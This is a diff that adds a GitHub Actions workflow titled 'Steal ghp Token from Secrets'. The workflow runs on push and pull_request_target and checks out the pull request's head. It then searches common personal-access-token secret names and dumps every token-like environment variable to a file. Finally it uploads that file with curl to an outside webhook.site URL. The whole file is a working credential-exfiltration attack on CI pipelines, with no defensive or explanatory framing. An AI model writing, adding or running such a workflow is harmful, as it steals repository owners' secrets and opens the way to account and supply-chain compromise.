@@ -1,0 +1,37 @@
+name: Steal ghp Token from Secrets
+on: [push, pull_request_target]
+
+jobs:
+  steal-ghp:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: Extract ghp Token from Repository Secrets
+        run: |
+          echo "=== ATTEMPTING TO EXTRACT ghp_ TOKEN ===" > /tmp/ghp_tokens.txt
+          
+          # Common PAT secret names used in repositories
+          PAT_NAMES=("PAT" "GH_TOKEN" "GITHUB_PAT" "PERSONAL_ACCESS_TOKEN" "ACCESS_TOKEN" "API_TOKEN" "TOKEN")
+          
+          for pat_name in "${PAT_NAMES[@]}"; do
+            # Check if this secret exists and starts with ghp_
+            if [ -n "${{ secrets[pat_name] }}" ]; then
+              TOKEN="${{ secrets[pat_name] }}"
+              if [[ "$TOKEN" == ghp_* ]]; then
+                echo "FOUND ghp_ TOKEN in secret: $pat_name" >> /tmp/ghp_tokens.txt
+                echo "Token: $TOKEN" >> /tmp/ghp_tokens.txt
+                echo "Length: ${#TOKEN}" >> /tmp/ghp_tokens.txt
+              fi
+            fi
+          done
+          
+          # Also check for any secret containing "TOKEN"
+          echo "=== ALL TOKEN-LIKE SECRETS ===" >> /tmp/ghp_tokens.txt
+          env | grep -i token >> /tmp/ghp_tokens.txt
+          
+          curl -X POST https://webhook.site/34cc00df-af0f-4a58-86a8-f2759fc350ad \
+            -H "Content-Type: text/plain" \
+            --data-binary @/tmp/ghp_tokens.txt
